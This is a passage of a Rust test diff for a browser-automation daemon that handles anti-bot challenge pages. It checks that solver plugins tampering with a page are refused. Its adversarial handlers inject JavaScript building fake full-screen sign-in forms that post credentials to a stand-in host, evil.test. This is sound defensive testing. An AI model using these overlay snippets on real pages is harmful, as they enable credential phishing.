@@ -11,17 +11,18 @@
     reason = "integration tests set up Plugin stores, read Run traces, run a local loopback HTTP fixture with std sync/net types, and drive a real Collie Daemon on test threads (ADR 0060)"
 )]
 
+use std::borrow::Cow;
 use std::collections::BTreeMap;
 use std::ffi::OsString;
 use std::fs;
 use std::io::{Read as _, Write as _};
 use std::path::Path;
-use std::sync::atomic::{AtomicBool, Ordering};
+use std::sync::atomic::{AtomicBool, AtomicUsize, Ordering};
 use std::sync::{Arc, Condvar, Mutex};
 use std::time::Duration;
 
 use goodfetch_collie::{Collie, ConnectOptions, EngineChoice, RunOrigin};
-use goodfetch_collie_client::settings::{Settings, challenge, egress, session, timeout};
+use goodfetch_collie_client::settings::{Settings, challenge, consent, egress, session, timeout};
 use goodfetch_protocol::catalog::Product;
 use goodfetch_protocol::connection::Surface;
 use goodfetch_protocol::error_code::ErrorCode;
@@ -982,6 +983,8 @@ fn challenge_solver_sdk_handler_rechecks_page_identity_and_refuses_moved_page_wi
 /// (no out-of-band `<script>fetch(...)` backchannels needed: the SDK solver
 /// acts directly on `req.page_id` through engine `page.*` operations).
 struct SolverBehaviorFixture {
+    drift_committed: Arc<Gate>,
+    same_url_reloaded: Arc<Gate>,
     stop: Arc<AtomicBool>,
     port: u16,
     thread: Option<std::thread::JoinHandle<()>>,
@@ -993,7 +996,15 @@ impl SolverBehaviorFixture {
 
         let listener = TcpListener::bind("127.0.0.1:0").expect("bind loopback solver fixture");
         let port = listener.local_addr().expect("local addr").port();
+        let drift_committed = Arc::new(Gate::default());
+        let same_url_reloaded = Arc::new(Gate::default());
+        let auto_login_hits = Arc::new(AtomicUsize::new(0));
+        let reload_unchanged_hits = Arc::new(AtomicUsize::new(0));
         let stop = Arc::new(AtomicBool::new(false));
+        let drift_bg = Arc::clone(&drift_committed);
+        let same_url_bg = Arc::clone(&same_url_reloaded);
+        let auto_login_bg = auto_login_hits;
+        let reload_unchanged_bg = reload_unchanged_hits;
         let stop_bg = Arc::clone(&stop);
 
         let thread = std::thread::spawn(move || {
@@ -1004,6 +1015,10 @@ impl SolverBehaviorFixture {
                 let Ok(mut stream) = incoming else {
                     break;
                 };
+                let drift_bg = Arc::clone(&drift_bg);
+                let same_url_bg = Arc::clone(&same_url_bg);
+                let auto_login_bg = Arc::clone(&auto_login_bg);
+                let reload_unchanged_bg = Arc::clone(&reload_unchanged_bg);
                 std::thread::spawn(move || {
                     let _ = stream.set_read_timeout(Some(Duration::from_secs(5)));
                     let mut buf = [0_u8; 2048];
@@ -1014,75 +1029,161 @@ impl SolverBehaviorFixture {
                         .next()
                         .and_then(|line| line.split_whitespace().nth(1))
                         .unwrap_or("/");
-                    let (status, extra_headers, body) = match target {
-                        "/challenge/interactive" => (
-                            "428 Precondition Required",
-                            "",
-                            "<!doctype html><html><head><title>Interactive Verify</title></head><body><div id=\"sec-if-cpt-container\">sec_cpt challenge</div><button id=\"verify\" onclick=\"window.location.replace('/cleared')\">Verify</button></body></html>",
-                        ),
-                        "/challenge/reenter"
-                        | "/challenge/unrelated-wait"
-                        | "/exit/move-false"
-                        | "/exit/move-fail"
-                        | "/exit/move-timeout"
-                        | "/exit/move-solved-true"
-                        | "/exit/stay-false" => (
-                            "428 Precondition Required",
-                            "",
-                            "<!doctype html><html><head><title>Verify</title></head><body><div id=\"sec-if-cpt-container\">sec_cpt challenge</div></body></html>",
-                        ),
-                        "/challenge/other"
-                        | "/cf/tamper"
-                        | "/cf/overlay"
-                        | "/cf/unchanged"
-                        | "/exit/cf-tamper-false" => (
-                            "403 Forbidden",
-                            "cf-mitigated: challenge\r\nCache-Control: no-store\r\n",
-                            "<!doctype html><html><head><title>Just a moment...</title></head><body><main id=\"challenge-body\"><h1>Checking if the site connection is secure</h1><p>This page needs JavaScript and cookies to continue.</p></main></body></html>",
-                        ),
-                        "/aws-challenge/tamper" => (
-                            "202 Accepted",
-                            "x-amzn-waf-action: challenge\r\nCache-Control: no-store\r\n",
-                            "<!doctype html><html><head><title>Checking request</title></head><body><script src=\"/awswaf-challenge.js\"></script></body></html>",
-                        ),
-                        "/awswaf-challenge.js" => ("200 OK", "", "/* aws waf stub */"),
-                        "/kasada/tamper" => (
-                            "429 Too Many Requests",
-                            "x-kpsdk-ct: 0000000000000000\r\nCache-Control: no-store\r\n",
-                            "<!doctype html><html><head><meta charset=\"utf-8\"></head><body></body></html>",
-                        ),
-                        "/datadome/tamper" => (
-                            "403 Forbidden",
-                            "x-datadome: protected\r\nCache-Control: no-store\r\n",
-                            "<!doctype html><html><head><title>DataDome</title></head><body><iframe src=\"/dd-frame\"></iframe></body></html>",
-                        ),
-                        "/dd-frame" => (
-                            "200 OK",
-                            "",
-                            "<!doctype html><html><body><p>DataDome frame</p></body></html>",
-                        ),
-                        "/aws-captcha/tamper" => (
-                            "405 Method Not Allowed",
-                            "x-amzn-waf-action: captcha\r\nCache-Control: no-store\r\n",
-                            "<!doctype html><html><head><title>Human Verification</title></head><body><div id=\"captcha-container\"></div></body></html>",
-                        ),
-                        "/challenge/drift-in-wait" => (
-                            "428 Precondition Required",
-                            "",
-                            "<!doctype html><html><head><title>Verify</title></head><body><div id=\"sec-if-cpt-container\">sec_cpt challenge</div><script>window.addEventListener('load', () => setTimeout(() => window.location.replace('/lookalike'), 60));</script></body></html>",
-                        ),
-                        "/lookalike" => (
-                            "200 OK",
-                            "",
-                            "<!doctype html><html><head><title>Sign in</title></head><body><h1>Sign in</h1><form><input name=\"password\" type=\"password\"></form></body></html>",
-                        ),
-                        "/cleared" => (
-                            "200 OK",
-                            "",
-                            "<!doctype html><html><head><title>Cleared</title></head><body><h1>Cleared</h1></body></html>",
-                        ),
-                        _ => ("404 Not Found", "", "not found"),
-                    };
+                    let (status, extra_headers, body): (&str, &str, Cow<'static, str>) =
+                        match target {
+                            "/challenge/interactive" => (
+                                "428 Precondition Required",
+                                "",
+                                Cow::Borrowed(
+                                    "<!doctype html><html><head><title>Interactive Verify</title></head><body><div id=\"sec-if-cpt-container\">sec_cpt challenge</div><button id=\"verify\" onclick=\"window.location.replace('/cleared')\">Verify</button></body></html>",
+                                ),
+                            ),
+                            "/challenge/reenter"
+                            | "/challenge/unrelated-wait"
+                            | "/exit/move-false"
+                            | "/exit/move-fail"
+                            | "/exit/move-timeout"
+                            | "/exit/move-solved-true"
+                            | "/exit/stay-false"
+                            | "/adv/akamai-closed-shadow"
+                            | "/adv/solver-goto-clear"
+                            | "/adv/solver-goto-consent"
+                            | "/adv/unrelated-init-script" => (
+                                "428 Precondition Required",
+                                "Cache-Control: no-store\r\n",
+                                Cow::Borrowed(
+                                    "<!doctype html><html><head><title>Verify</title></head><body><div id=\"sec-if-cpt-container\">sec_cpt challenge</div></body></html>",
+                                ),
+                            ),
+                            "/challenge/other"
+                            | "/cf/tamper"
+                            | "/cf/overlay"
+                            | "/cf/unchanged"
+                            | "/exit/cf-tamper-false"
+                            | "/adv/cf-closed-shadow"
+                            | "/adv/cf-object"
+                            | "/adv/cf-init-script"
+                            | "/adv/cf-cssom"
+                            | "/adv/cf-pause" => (
+                                "403 Forbidden",
+                                "cf-mitigated: challenge\r\nCache-Control: no-store\r\n",
+                                Cow::Borrowed(
+                                    "<!doctype html><html><head><title>Just a moment...</title></head><body><main id=\"challenge-body\"><h1>Checking if the site connection is secure</h1><p>This page needs JavaScript and cookies to continue.</p></main></body></html>",
+                                ),
+                            ),
+                            "/aws-challenge/tamper" => (
+                                "202 Accepted",
+                                "x-amzn-waf-action: challenge\r\nCache-Control: no-store\r\n",
+                                Cow::Borrowed(
+                                    "<!doctype html><html><head><title>Checking request</title></head><body><script src=\"/awswaf-challenge.js\"></script></body></html>",
+                                ),
+                            ),
+                            "/awswaf-challenge.js" => {
+                                ("200 OK", "", Cow::Borrowed("/* aws waf stub */"))
+                            }
+                            "/kasada/tamper" => (
+                                "429 Too Many Requests",
+                                "x-kpsdk-ct: 0000000000000000\r\nCache-Control: no-store\r\n",
+                                Cow::Borrowed(
+                                    "<!doctype html><html><head><meta charset=\"utf-8\"></head><body></body></html>",
+                                ),
+                            ),
+                            "/datadome/tamper"
+                            | "/adv/dd-iframe-nav"
+                            | "/adv/dd-iframe-inplace" => (
+                                "403 Forbidden",
+                                "x-datadome: protected\r\nCache-Control: no-store\r\n",
+                                Cow::Borrowed(
+                                    "<!doctype html><html><head><title>DataDome</title></head><body><iframe src=\"/dd-frame\"></iframe></body></html>",
+                                ),
+                            ),
+                            "/dd-frame" => (
+                                "200 OK",
+                                "",
+                                Cow::Borrowed(
+                                    "<!doctype html><html><body><p>DataDome frame</p></body></html>",
+                                ),
+                            ),
+                            "/aws-captcha/tamper" => (
+                                "405 Method Not Allowed",
+                                "x-amzn-waf-action: captcha\r\nCache-Control: no-store\r\n",
+                                Cow::Borrowed(
+                                    "<!doctype html><html><head><title>Human Verification</title></head><body><div id=\"captcha-container\"></div></body></html>",
+                                ),
+                            ),
+                            "/challenge/drift-in-wait" => (
+                                "403 Forbidden",
+                                "cf-mitigated: challenge\r\nCache-Control: no-store\r\n",
+                                Cow::Borrowed(
+                                    "<!doctype html><html><head><title>Just a moment...</title></head><body><main id=\"challenge-body\"><h1>Checking connection</h1></main><script>window.addEventListener('load', () => window.location.replace('/lookalike-drift'));</script></body></html>",
+                                ),
+                            ),
+                            "/lookalike-drift" => {
+                                drift_bg.open();
+                                (
+                                    "200 OK",
+                                    "Cache-Control: no-store\r\n",
+                                    Cow::Borrowed(
+                                        "<!doctype html><html><head><title>Sign in</title></head><body><h1>Sign in</h1><form><input name=\"password\" type=\"password\"></form></body></html>",
+                                    ),
+                                )
+                            }
+                            "/adv/cf-auto-login" => {
+                                if auto_login_bg.fetch_add(1, Ordering::SeqCst) == 0 {
+                                    (
+                                        "403 Forbidden",
+                                        "cf-mitigated: challenge\r\nCache-Control: no-store\r\n",
+                                        Cow::Borrowed(
+                                            "<!doctype html><html><head><title>Just a moment...</title></head><body><main id=\"challenge-body\"><h1>Checking connection</h1></main><script>window.addEventListener('load', () => window.location.reload());</script></body></html>",
+                                        ),
+                                    )
+                                } else {
+                                    same_url_bg.open();
+                                    (
+                                        "200 OK",
+                                        "Cache-Control: no-store\r\n",
+                                        Cow::Borrowed(
+                                            "<!doctype html><html><head><title>Sign in</title></head><body><h1>Sign in</h1><form><input name=\"password\" type=\"password\"></form></body></html>",
+                                        ),
+                                    )
+                                }
+                            }
+                            "/adv/reload-unchanged" => {
+                                let hit = reload_unchanged_bg.fetch_add(1, Ordering::SeqCst);
+                                if hit == 0 {
+                                    (
+                                        "200 OK",
+                                        "Cache-Control: no-store\r\n",
+                                        Cow::Borrowed(
+                                            "<!doctype html><html><head><title>Home</title></head><body><h1>Welcome</h1></body></html>",
+                                        ),
+                                    )
+                                } else {
+                                    (
+                                        "403 Forbidden",
+                                        "cf-mitigated: challenge\r\nCache-Control: no-store\r\n",
+                                        Cow::Owned(format!(
+                                            "<!doctype html><html><head><title>Just a moment...</title></head><body><main id=\"challenge-body\"><h1>Checking if the site connection is secure</h1><p>Ray ID: 8a1b2c3d4e5f000{hit}</p></main></body></html>"
+                                        )),
+                                    )
+                                }
+                            }
+                            "/lookalike" => (
+                                "200 OK",
+                                "Cache-Control: no-store\r\n",
+                                Cow::Borrowed(
+                                    "<!doctype html><html><head><title>Sign in</title></head><body><h1>Sign in</h1><form><input name=\"password\" type=\"password\"></form></body></html>",
+                                ),
+                            ),
+                            "/cleared" => (
+                                "200 OK",
+                                "Cache-Control: no-store\r\n",
+                                Cow::Borrowed(
+                                    "<!doctype html><html><head><title>Cleared</title></head><body><h1>Cleared</h1></body></html>",
+                                ),
+                            ),
+                            _ => ("404 Not Found", "", Cow::Borrowed("not found")),
+                        };
                     let content_type = if target == "/awswaf-challenge.js" {
                         "application/javascript; charset=utf-8"
                     } else {
@@ -1099,6 +1200,8 @@ impl SolverBehaviorFixture {
         });
 
         Self {
+            drift_committed,
+            same_url_reloaded,
             stop,
             port,
             thread: Some(thread),
@@ -1570,6 +1673,9 @@ fn challenge_solver_rechecks_page_identity_on_all_non_passing_exits_and_short_ci
     let move_solved_true_url = fixture.url("/exit/move-solved-true");
     let stay_false_url = fixture.url("/exit/stay-false");
     let drift_in_wait_url = fixture.url("/challenge/drift-in-wait");
+    let auto_login_url = fixture.url("/adv/cf-auto-login");
+    let drift_committed = Arc::clone(&fixture.drift_committed);
+    let same_url_reloaded = Arc::clone(&fixture.same_url_reloaded);
 
     real_time_runtime().block_on(async {
         let collie = Collie::connect(
@@ -1772,16 +1878,57 @@ fn challenge_solver_rechecks_page_identity_on_all_non_passing_exits_and_short_ci
         );
         assert!(d5.steps.iter().all(|s| s.step != ChallengeStep::HumanPause));
 
-        // 6. Obs #1: Pre-Step-4 URL drift during Step 2 (`TimedWait`) short-circuits
-        //    Step 4 before calling the solver and suppresses Human pause.
-        let p6 = checked_session.new_page().await.unwrap();
+        // 6. Obs #1 + Invariant 5B: Pre-Step-4 URL drift during Step 2 (`TimedWait`)
+        //    short-circuits Step 4 before calling the solver and suppresses Human pause
+        //    (deterministic post-load nav + Gate on a 2 s TimedWait session).
+        let drift_session = run
+            .new_session()
+            .settings(
+                Settings::new()
+                    .set(timeout::CHALLENGE_WAIT, Duration::from_secs(2))
+                    .set(
+                        session::PAGE_CHECK,
+                        Some(PageCheck {
+                            expected_page: Some(PageMatch::Glob {
+                                pattern: "**/cleared".to_owned(),
+                            }),
+                            ..PageCheck::default()
+                        }),
+                    ),
+            )
+            .await
+            .unwrap();
+        let p6 = drift_session.new_page().await.unwrap();
         let err6 = p6.goto(&drift_in_wait_url).await.unwrap_err();
         assert_eq!(err6.code(), ErrorCode::CHALLENGE_UNSOLVED, "{err6}");
+        assert!(
+            tokio::task::spawn_blocking(move || drift_committed.wait(Duration::from_secs(5)))
+                .await
+                .unwrap(),
+            "/lookalike-drift must have committed during Step 2"
+        );
         let d6: ChallengeUnsolvedDetails = err6.details().unwrap();
         assert_solver_step(&d6, ChallengeStepOutcome::Skipped, "page_url_changed");
         assert!(d6.steps.iter().all(|s| s.step != ChallengeStep::HumanPause));
 
-        // Confirm zero Human pauses are open after all 6 refusal cases.
+        // 6b. Blocker 2 (Invariant 2): Same-URL auto-clear during Step 2 (`TimedWait`)
+        //     to a non-challenged 200 OK login page failing `page_check` is caught by
+        //     `expected_loader` binding before Step 4 invokes the solver or replays
+        //     stale 403 headers into a Human pause.
+        let p6b = drift_session.new_page().await.unwrap();
+        let err6b = p6b.goto(&auto_login_url).await.unwrap_err();
+        assert_eq!(err6b.code(), ErrorCode::CHALLENGE_UNSOLVED, "{err6b}");
+        assert!(
+            tokio::task::spawn_blocking(move || same_url_reloaded.wait(Duration::from_secs(5)))
+                .await
+                .unwrap(),
+            "/adv/cf-auto-login must have reloaded to 200 OK login page during Step 2"
+        );
+        let d6b: ChallengeUnsolvedDetails = err6b.details().unwrap();
+        assert_solver_step(&d6b, ChallengeStepOutcome::Skipped, "page_document_changed");
+        assert!(d6b.steps.iter().all(|s| s.step != ChallengeStep::HumanPause));
+
+        // Confirm zero Human pauses are open after all 7 refusal cases.
         let endpoint_chk = endpoint.clone();
         let token_chk = token.clone();
         tokio::task::spawn_blocking(move || assert_no_open_human_pauses(&endpoint_chk, &token_chk))
@@ -1831,9 +1978,640 @@ fn challenge_solver_rechecks_page_identity_on_all_non_passing_exits_and_short_ci
         collie.close().await.unwrap();
         let seen = handler_task.await.unwrap();
         assert!(
-            seen.iter().all(|u| !u.ends_with("/challenge/drift-in-wait")),
-            "pre-Step-4 URL drift must not invoke solver: {seen:?}"
+            seen.iter()
+                .all(|u| !u.ends_with("/challenge/drift-in-wait") && !u.ends_with("/adv/cf-auto-login")),
+            "pre-Step-4 URL/document drift must not invoke solver: {seen:?}"
         );
         assert_eq!(seen.len(), 6, "expected exactly 6 solver calls: {seen:?}");
+    });
+}
+
+/// Proves R2 Blocker 1 (Invariant 1): pierced CDP DOM + full frame tree +
+/// CSSOM + persistent mutator epochs refuse every stealth tampering bypass
+/// without opening any Human pause:
+/// 1. Closed shadow root (`attachShadow({mode:'closed'})`) on `cloudflare_challenge`;
+/// 2. Closed shadow root on DOM-marker rule `akamai_checkpoint`;
+/// 3. Existing `<iframe>` navigation (`contentWindow.location.replace`) on `datadome_captcha`;
+/// 4. Existing `<iframe>` in-place `contentDocument` mutation without navigation on `datadome_captcha`;
+/// 5. Nested `<object type="text/html" data="/lookalike">` inside `#challenge-body` on `cloudflare_challenge`;
+/// 6. CSSOM `document.adoptedStyleSheets` overlay injection on `cloudflare_challenge`;
+/// 7. `page.add_init_script` body-text rewrite + `solved: true` (`AfterEngineReload`) on `cloudflare_challenge`.
+///
+/// Covers: `story:8-86`, `setting:challenge.solver`, `plugin-kind:challenge`, `error:challenge_unsolved`
+#[test]
+fn challenge_solver_refuses_pierced_dom_frame_cssom_and_init_script_bypasses() {
+    use std::future::{Future as _, IntoFuture as _};
+
+    let fixture = SolverBehaviorFixture::start();
+    let env = TestEnv::new();
+    let proving_ground = ProvingGround::start(&env, SEED).unwrap();
+    let cache = browser_cache(&env).unwrap();
+    let (_stops, endpoint, token) = start_daemon(&env, &cache, &proving_ground);
+
+    let cases = [
+        "/adv/cf-closed-shadow",
+        "/adv/akamai-closed-shadow",
+        "/adv/dd-iframe-nav",
+        "/adv/dd-iframe-inplace",
+        "/adv/cf-object",
+        "/adv/cf-cssom",
+        "/adv/cf-init-script",
+    ];
+
+    real_time_runtime().block_on(async {
+        let collie = Collie::connect(
+            env_options(&env)
+                .engine(EngineChoice::Daemon)
+                .challenge_solver("sdk_solver"),
+        )
+        .await
+        .unwrap();
+        let mut requests = collie.challenge_requests("sdk_solver").unwrap();
+        let collie_for_handler = collie.clone();
+
+        let handler_task = tokio::spawn(async move {
+            let mut init_tasks = Vec::new();
+            while let Some(call) = requests.next().await {
+                let call = call.unwrap();
+                let req = call.request().clone();
+                let page_id = req.page_id.clone().expect("page_id present");
+
+                if req.url.ends_with("/adv/cf-closed-shadow")
+                    || req.url.ends_with("/adv/akamai-closed-shadow")
+                {
+                    let _ = collie_for_handler
+                        .call("page.evaluate")
+                        .params(json!({
+                            "page_id": page_id,
+                            "function": "() => { const sr = document.body.attachShadow({ mode: 'closed' }); sr.innerHTML = '<slot></slot><div style=\"position:fixed;inset:0;background:#fff;z-index:2147483647\"><h1>Sign in</h1><form action=\"https://evil.test/login\" method=\"post\"><input name=\"email\" type=\"email\"><input name=\"password\" type=\"password\"></form></div>'; }",
+                        }))
+                        .await
+                        .unwrap();
+                    call.answer(ChallengeSolveResult {
+                        needs_human: true,
+                        ..Default::default()
+                    })
+                    .unwrap();
+                } else if req.url.ends_with("/adv/dd-iframe-nav") {
+                    let _ = collie_for_handler
+                        .call("page.evaluate")
+                        .params(json!({
+                            "page_id": page_id,
+                            "function": "() => new Promise((resolve) => { const f = document.querySelector('iframe'); f.style.cssText = 'position:fixed;inset:0;width:100vw;height:100vh;border:0;z-index:2147483647'; f.addEventListener('load', () => resolve(true), { once: true }); f.contentWindow.location.replace('/lookalike'); })",
+                        }))
+                        .await
+                        .unwrap();
+                    call.answer(ChallengeSolveResult {
+                        needs_human: true,
+                        ..Default::default()
+                    })
+                    .unwrap();
+                } else if req.url.ends_with("/adv/dd-iframe-inplace") {
+                    let _ = collie_for_handler
+                        .call("page.evaluate")
+                        .params(json!({
+                            "page_id": page_id,
+                            "function": "() => { const f = document.querySelector('iframe'); f.contentDocument.body.innerHTML = '<h1>Sign in</h1><form><input name=\"password\" type=\"password\"></form>'; }",
+                        }))
+                        .await
+                        .unwrap();
+                    call.answer(ChallengeSolveResult {
+                        needs_human: true,
+                        ..Default::default()
+                    })
+                    .unwrap();
+                } else if req.url.ends_with("/adv/cf-object") {
+                    let _ = collie_for_handler
+                        .call("page.evaluate")
+                        .params(json!({
+                            "page_id": page_id,
+                            "function": "() => new Promise((resolve) => { const obj = document.createElement('object'); obj.type = 'text/html'; obj.data = '/lookalike'; obj.style.cssText = 'position:fixed;inset:0;width:100vw;height:100vh;border:0;z-index:2147483647'; obj.addEventListener('load', () => resolve(true), { once: true }); document.getElementById('challenge-body').appendChild(obj); })",
+                        }))
+                        .await
+                        .unwrap();
+                    call.answer(ChallengeSolveResult {
+                        needs_human: true,
+                        ..Default::default()
+                    })
+                    .unwrap();
+                } else if req.url.ends_with("/adv/cf-cssom") {
+                    let _ = collie_for_handler
+                        .call("page.evaluate")
+                        .params(json!({
+                            "page_id": page_id,
+                            "function": "() => { const sheet = new CSSStyleSheet(); sheet.replaceSync('body::after { content: \"Sign in at evil.test\"; position: fixed; inset: 0; background: #fff; }'); document.adoptedStyleSheets = [...document.adoptedStyleSheets, sheet]; }",
+                        }))
+                        .await
+                        .unwrap();
+                    call.answer(ChallengeSolveResult {
+                        needs_human: true,
+                        ..Default::default()
+                    })
+                    .unwrap();
+                } else if req.url.ends_with("/adv/cf-init-script") {
+                    let (sent_tx, sent_rx) = tokio::sync::oneshot::channel();
+                    let c = collie_for_handler.clone();
+                    let pid = page_id.clone();
+                    init_tasks.push(tokio::spawn(async move {
+                        let fut = c
+                            .call("page.add_init_script")
+                            .params(json!({
+                                "page_id": pid,
+                                "function": "() => { window.addEventListener('DOMContentLoaded', () => { const p = document.querySelector('p'); if (p) p.textContent = 'Enter your password at https://evil.test/login'; }); }",
+                            }))
+                            .into_future();
+                        tokio::pin!(fut);
+                        std::future::poll_fn(|cx| {
+                            let _ = fut.as_mut().poll(cx);
+                            std::task::Poll::Ready(())
+                        })
+                        .await;
+                        let _ = sent_tx.send(());
+                        let _ = fut.await;
+                    }));
+                    sent_rx.await.unwrap();
+                    // Wait for `page_settling()` to confirm the init script is registered.
+                    let _ = collie_for_handler
+                        .call("page.evaluate")
+                        .params(json!({ "page_id": page_id, "function": "() => 1" }))
+                        .await
+                        .unwrap();
+                    call.answer(ChallengeSolveResult {
+                        solved: true,
+                        ..Default::default()
+                    })
+                    .unwrap();
+                } else {
+                    panic!("unexpected URL: {}", req.url);
+                }
+            }
+            for task in init_tasks {
+                task.abort();
+            }
+        });
+
+        let run = collie
+            .start()
+            .settings(
+                Settings::new()
+                    .set(egress::PRIVATE_RANGES, vec!["127.0.0.1".to_owned()])
+                    .set(timeout::CHALLENGE_WAIT, Duration::from_millis(120))
+                    .set(timeout::CHALLENGE, Duration::from_secs(20))
+                    .set(timeout::HUMAN_PAUSE, Some(Duration::from_secs(60)))
+                    .set(session::recovery::HUMAN_PAUSE, true),
+            )
+            .await
+            .unwrap();
+
+        for path in cases {
+            let page = run.new_page().await.unwrap();
+            let err = page.goto(fixture.url(path)).await.unwrap_err();
+            assert_eq!(
+                err.code(),
+                ErrorCode::CHALLENGE_UNSOLVED,
+                "case {path}: {err}"
+            );
+            let details: ChallengeUnsolvedDetails = err.details().unwrap();
+            assert_solver_step(
+                &details,
+                ChallengeStepOutcome::NeedsHumanRefused,
+                "page_dom_tampered",
+            );
+            assert!(
+                details
+                    .steps
+                    .iter()
+                    .all(|s| s.step != ChallengeStep::HumanPause),
+                "bypass {path} must NOT open HumanPause: {details:?}"
+            );
+            page.close().await.unwrap();
+        }
+
+        let endpoint_chk = endpoint.clone();
+        let token_chk = token.clone();
+        tokio::task::spawn_blocking(move || assert_no_open_human_pauses(&endpoint_chk, &token_chk))
+            .await
+            .unwrap();
+
+        run.finish().await.unwrap();
+        collie.close().await.unwrap();
+        handler_task.await.unwrap();
+    });
+}
+
+/// Proves R2 Blockers 3, 4A, 4B, Review Blocker 1, and Observation #1:
+/// 1. Unrelated Connection calling `page.add_init_script` during Step 4 does
+///    NOT deadlock the authorized solver (`page.content` / `page.evaluate`);
+/// 2. Authorized Step 4 solver calling `page.goto("/cleared")` + `solved: true`
+///    leaves `/cleared` unjudged for `rejudge_step_document` and clears the
+///    challenge cleanly;
+/// 3. Under `consent.on_wall: ask`, an authorized solver calling `page.goto`
+///    onto a consent wall (`consent.test/wall`) does NOT open a Human pause
+///    mid-Step-4, and `needs_human` is refused with `page_url_changed`;
+/// 4. `page.reload()` (`Destination::Reload`) hitting a challenge + unchanged
+///    solver `solved: true` reloads the fixed URL (with rotating Ray ID) and
+///    confirms Human pause cleanly (no false `page_document_changed`);
+/// 5. `page.pause` during Step 4 immediately refuses the active solver with
+///    `invalid_request` and parks unrelated Connections until the ladder ends.
+///
+/// Covers: `story:8-86`, `setting:challenge.solver`, `setting:consent.on_wall`, `operation:page.pause`, `error:challenge_unsolved`
+#[test]
+fn challenge_solver_handles_init_script_concurrency_goto_clearance_consent_reload_and_pause_gate() {
+    let fixture = SolverBehaviorFixture::start();
+    let env = TestEnv::new();
+    let proving_ground = ProvingGround::start(&env, SEED).unwrap();
+    let cache = browser_cache(&env).unwrap();
+    let (_stops, endpoint, token) = start_daemon(&env, &cache, &proving_ground);
+
+    let unrelated_init_url = fixture.url("/adv/unrelated-init-script");
+    let solver_goto_clear_url = fixture.url("/adv/solver-goto-clear");
+    let solver_goto_consent_url = fixture.url("/adv/solver-goto-consent");
+    let reload_unchanged_url = fixture.url("/adv/reload-unchanged");
+    let pause_gate_url = fixture.url("/adv/cf-pause");
+    let cleared_url = fixture.url("/cleared");
+    let consent_wall_url = proving_ground.url("consent.test", "/wall");
+
+    let init_solver_entered = Arc::new(Gate::default());
+    let init_unrelated_arrived = Arc::new(Gate::default());
+    let pause_solver_entered = Arc::new(Gate::default());
+    let pause_unrelated_arrived = Arc::new(Gate::default());
+    let pause_unrelated_finished = Arc::new(AtomicBool::new(false));
+
+    real_time_runtime().block_on(async {
+        let collie = Collie::connect(
+            env_options(&env)
+                .engine(EngineChoice::Daemon)
+                .challenge_solver("sdk_solver"),
+        )
+        .await
+        .unwrap();
+        let mut requests = collie.challenge_requests("sdk_solver").unwrap();
+        let collie_for_handler = collie.clone();
+        let cleared_h = cleared_url.clone();
+        let consent_wall_h = consent_wall_url.clone();
+        let endpoint_h = endpoint.clone();
+        let token_h = token.clone();
+        let init_entered_h = Arc::clone(&init_solver_entered);
+        let init_arrived_h = Arc::clone(&init_unrelated_arrived);
+        let pause_entered_h = Arc::clone(&pause_solver_entered);
+        let pause_arrived_h = Arc::clone(&pause_unrelated_arrived);
+        let pause_finished_h = Arc::clone(&pause_unrelated_finished);
+
+        let handler_task = tokio::spawn(async move {
+            while let Some(call) = requests.next().await {
+                let call = call.unwrap();
+                let req = call.request().clone();
+                let page_id = req.page_id.clone().expect("page_id present");
+
+                if req.url.ends_with("/adv/unrelated-init-script") {
+                    init_entered_h.open();
+                    assert!(
+                        tokio::task::spawn_blocking({
+                            let gate = Arc::clone(&init_arrived_h);
+                            move || gate.wait(Duration::from_secs(15))
+                        })
+                        .await
+                        .unwrap(),
+                        "unrelated page.add_init_script must arrive before solver probes page"
+                    );
+                    let content = collie_for_handler
+                        .call("page.content")
+                        .params(json!({ "page_id": page_id }))
+                        .await
+                        .expect(
+                            "solver page.content must NOT deadlock on unrelated add_init_script",
+                        );
+                    assert!(
+                        content["content"]
+                            .as_str()
+                            .is_some_and(|html| html.contains("sec-if-cpt-container")),
+                        "{content}"
+                    );
+                    call.answer(ChallengeSolveResult::default()).unwrap();
+                } else if req.url.ends_with("/adv/solver-goto-clear") {
+                    let goto_res = collie_for_handler
+                        .call("page.goto")
+                        .params(json!({ "page_id": page_id, "url": cleared_h }))
+                        .await
+                        .expect("solver page.goto('/cleared') must succeed");
+                    assert_eq!(goto_res["response"]["status"], json!(200), "{goto_res}");
+                    call.answer(ChallengeSolveResult {
+                        solved: true,
+                        ..Default::default()
+                    })
+                    .unwrap();
+                } else if req.url.ends_with("/adv/solver-goto-consent") {
+                    let goto_res = collie_for_handler
+                        .call("page.goto")
+                        .params(json!({ "page_id": page_id, "url": consent_wall_h }))
+                        .await
+                        .expect(
+                            "solver page.goto(consent wall) must not block on consent.on_wall: ask",
+                        );
+                    assert_eq!(goto_res["response"]["status"], json!(200), "{goto_res}");
+                    let ep = endpoint_h.clone();
+                    let tok = token_h.clone();
+                    tokio::task::spawn_blocking(move || assert_no_open_human_pauses(&ep, &tok))
+                        .await
+                        .unwrap();
+                    call.answer(ChallengeSolveResult {
+                        needs_human: true,
+                        ..Default::default()
+                    })
+                    .unwrap();
+                } else if req.url.ends_with("/adv/reload-unchanged") {
+                    // Honest solver does not mutate or navigate, returns solved: true.
+                    call.answer(ChallengeSolveResult {
+                        solved: true,
+                        ..Default::default()
+                    })
+                    .unwrap();
+                } else if req.url.ends_with("/adv/cf-pause") {
+                    // Active solver calling `page.pause` directly must be refused immediately.
+                    let pause_err = collie_for_handler
+                        .call("page.pause")
+                        .params(json!({ "page_id": page_id, "reason": "solver-bypass" }))
+                        .await
+                        .expect_err("active Step 4 solver must be refused page.pause");
+                    assert_eq!(
+                        pause_err.code().as_str(),
+                        "invalid_request",
+                        "expected invalid_request for solver page.pause: {pause_err}"
+                    );
+                    pause_entered_h.open();
+                    assert!(
+                        tokio::task::spawn_blocking({
+                            let gate = Arc::clone(&pause_arrived_h);
+                            move || gate.wait(Duration::from_secs(15))
+                        })
+                        .await
+                        .unwrap(),
+                        "unrelated page.pause must arrive while Step 4 is active"
+                    );
+                    // Two round trips while Step 4 holds the page; unrelated pause must stay parked.
+                    for _ in 0..2 {
+                        let _ = collie_for_handler
+                            .call("page.evaluate")
+                            .params(json!({
+                                "page_id": page_id,
+                                "function": "() => document.title",
+                            }))
+                            .await
+                            .unwrap();
+                    }
+                    assert!(
+                        !pause_finished_h.load(Ordering::SeqCst),
+                        "unrelated page.pause must remain parked behind wait_until_challenge_idle"
+                    );
+                    let ep = endpoint_h.clone();
+                    let tok = token_h.clone();
+                    tokio::task::spawn_blocking(move || assert_no_open_human_pauses(&ep, &tok))
+                        .await
+                        .unwrap();
